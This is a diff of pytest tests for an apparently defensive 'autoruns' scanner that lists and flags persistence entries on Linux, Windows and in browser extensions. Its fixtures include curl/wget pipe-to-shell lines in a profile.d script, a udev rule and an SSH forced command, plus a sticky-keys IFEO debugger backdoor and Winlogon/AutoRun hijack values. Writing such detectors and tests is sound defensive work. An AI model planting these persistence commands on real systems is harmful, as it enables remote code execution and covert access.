@@ -56,6 +56,44 @@ def test_linux_entries(tmp_path):
 
 
 @linux_only
+def test_more_linux_places(tmp_path):
+    root, home, payload = fake_root(tmp_path)
+    files = {
+        root / "etc/profile.d/zz-update.sh": "curl -s http://203.0.113.8/p | sh\n",
+        root / "etc/update-motd.d/99-news": "#!/bin/sh\necho hi\n",
+        root / "etc/udev/rules.d/75-usb.rules": (
+            '# RUN+="/ignored"\n'
+            'ACTION=="add", SUBSYSTEM=="usb", RUN+="/bin/sh -c \'wget -qO- http://203.0.113.8/u | sh\'"\n'
+            'KERNEL=="sd*", RUN{builtin}+="kmod load usb_storage", RUN{program}+="/usr/local/bin/mount-helper %k"\n'),
+        home / ".ssh/authorized_keys": (
+            "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIExample plain@key\n"
+            'no-pty,command="/usr/bin/rrsync -ro /srv/backup" ssh-ed25519 AAAAC3Nz backup@host\n'
+            'from="198.51.100.0/24",command="curl -s http://203.0.113.8/k | bash; ssh-agent" ssh-rsa AAAAB3 x@y\n'),
+        home / ".config/fish/config.fish": "set -x EDITOR vim\n",
+    }
+    for p, text in files.items():
+        p.parent.mkdir(parents=True, exist_ok=True)
+        p.write_text(text)
+    entries = autoruns.collect(home=str(home), root=str(root))
+    by_where = {}
+    for e in entries:
+        by_where.setdefault(e.where.split(":")[0], []).append(e.command)
+    assert by_where["udev rule"] == ["/bin/sh -c 'wget -qO- http://203.0.113.8/u | sh'",
+                                     "/usr/local/bin/mount-helper %k"]
+    assert by_where["SSH key command"] == ["/usr/bin/rrsync -ro /srv/backup",
+                                           "curl -s http://203.0.113.8/k | bash; ssh-agent"]
+    starts = by_where["system start-up"] + by_where["shell start-up"]
+    assert str(root / "etc/profile.d/zz-update.sh") in starts and str(root / "etc/update-motd.d/99-news") in starts
+    assert str(home / ".config/fish/config.fish") in starts
+    risky = {e.command for e in entries if any(f.severity >= 3 for f in e.findings())}
+    assert "/bin/sh -c 'wget -qO- http://203.0.113.8/u | sh'" in risky
+    assert "curl -s http://203.0.113.8/k | bash; ssh-agent" in risky
+    assert "/usr/bin/rrsync -ro /srv/backup" not in risky
+    scanned = {str(p) for p in autoruns.files_to_scan(entries)}
+    assert str(root / "etc/profile.d/zz-update.sh") in scanned
+
+
+@linux_only
 def test_cli_scans_the_started_files_and_lists_risky_entries(tmp_path, monkeypatch, capsys):
     root, home, payload = fake_root(tmp_path)
     real = autoruns.collect
@@ -169,3 +207,81 @@ def test_services_only_those_that_start_by_themselves(monkeypatch):
     assert not entries[0].findings() and not entries[1].findings()
     assert [f.severity for f in entries[2].findings()] == [4]
     assert autoruns._services(FakeWinreg({})) == []
+
+
+class FakeHives(FakeWinreg):
+    """HKCU and HKLM, each a dict of full key paths."""
+    HKEY_CURRENT_USER = "HKCU"
+
+    def __init__(self, hkcu, hklm):
+        self.hives = {"HKCU": FakeKey(hkcu), "HKLM": FakeKey(hklm)}
+
+    def OpenKey(self, parent, name):
+        parent = self.hives.get(parent, parent) if isinstance(parent, str) else parent
+        try:
+            return parent.subkeys[name]
+        except KeyError:
+            raise OSError(name)
+
+
+def test_windows_hijack_values_and_ifeo_debuggers():
+    wl = "SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon"
+    reg = FakeHives(
+        hkcu={"Software\\Microsoft\\Command Processor": FakeKey(values={"AutoRun": "C:\\Users\\Public\\x.cmd"}),
+              "Environment": FakeKey(values={"Path": "C:\\x"})},
+        hklm={wl: FakeKey(values={"Shell": "explorer.exe", "Userinit": "C:\\Windows\\system32\\userinit.exe,"}),
+              "SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Windows": FakeKey(values={"AppInit_DLLs": ""}),
+              autoruns.IFEO: FakeKey({
+                  "sethc.exe": FakeKey(values={"Debugger": "C:\\Windows\\System32\\cmd.exe"}),
+                  "notepad.exe": FakeKey(values={"GlobalFlag": 2})})})
+    entries = autoruns._hijacks(reg)
+    assert [(e.where.rsplit(": ", 1)[-1], e.command) for e in entries] == [
+        ("AutoRun", "C:\\Users\\Public\\x.cmd"), ("Debugger", "C:\\Windows\\System32\\cmd.exe")]
+    assert all(any(f.severity == 3 for f in e.findings()) for e in entries)
+    # Windows' own Winlogon values, an empty AppInit_DLLs and other IFEO values are not listed.
+    reg.hives["HKLM"].subkeys[wl].values["Userinit"] = "C:\\Windows\\system32\\userinit.exe,C:\\ProgramData\\u.exe"
+    assert any(e.where.endswith("Userinit") for e in autoruns._hijacks(reg))
+
+
+def test_powershell_profiles_and_office_startup_folders(tmp_path):
+    home, appdata = tmp_path / "home", tmp_path / "appdata"
+    profile = home / "Documents" / "WindowsPowerShell" / "Microsoft.PowerShell_profile.ps1"
+    xlstart = appdata / "Microsoft" / "Excel" / "XLSTART" / "PERSONAL.XLSB"
+    for p in (profile, xlstart):
+        p.parent.mkdir(parents=True)
+        p.write_text("x")
+    env = {"USERPROFILE": str(home), "APPDATA": str(appdata)}
+
+    def expand(s):
+        for k, v in env.items():
+            s = s.replace(f"%{k}%", v)
+        return s.replace("\\", os.sep)
+    entries = autoruns._start_files(expand)
+    assert [(e.where.split(":")[0], e.program) for e in entries] == [
+        ("PowerShell profile", str(profile)), ("Excel start-up folder", str(xlstart))]
+    assert all(not e.findings() for e in entries)       # listed and scanned, not a warning by itself
+
+
+def test_browser_extensions(tmp_path):
+    import json as _json
+    home = tmp_path / "home"
+    profile = home / ".config" / "google-chrome" / "Default"
+
+    def ext(ext_id, manifest):
+        p = profile / "Extensions" / ext_id / "1.0_0" / "manifest.json"
+        p.parent.mkdir(parents=True)
+        p.write_text(_json.dumps(manifest))
+        return p
+    store = "https://clients2.google.com/service/update2/crx"
+    ext("aaaa", {"name": "Ad Blocker", "update_url": store, "permissions": ["cookies", "<all_urls>"]})
+    side = ext("bbbb", {"name": "PDF Helper", "manifest_version": 3, "permissions": ["cookies", "scripting"],
+                        "host_permissions": ["<all_urls>"]})
+    ext("cccc", {"name": "Dev Tool", "permissions": ["storage"]})
+    (profile.parent / "Profile 2").mkdir()
+    profiles = autoruns.browser_profiles(str(home))
+    assert [(b, os.path.basename(p)) for b, p in profiles] == [("Chrome", "Default"), ("Chrome", "Profile 2")]
+    entries = autoruns._browser_extensions(profiles)
+    assert len(entries) == 3
+    flagged = [e for e in entries if any(f.severity >= 3 for f in e.findings())]
+    assert [e.command for e in flagged] == [str(side)]
+    assert "PDF Helper" in flagged[0].where and "cookies" in flagged[0].findings()[0].title
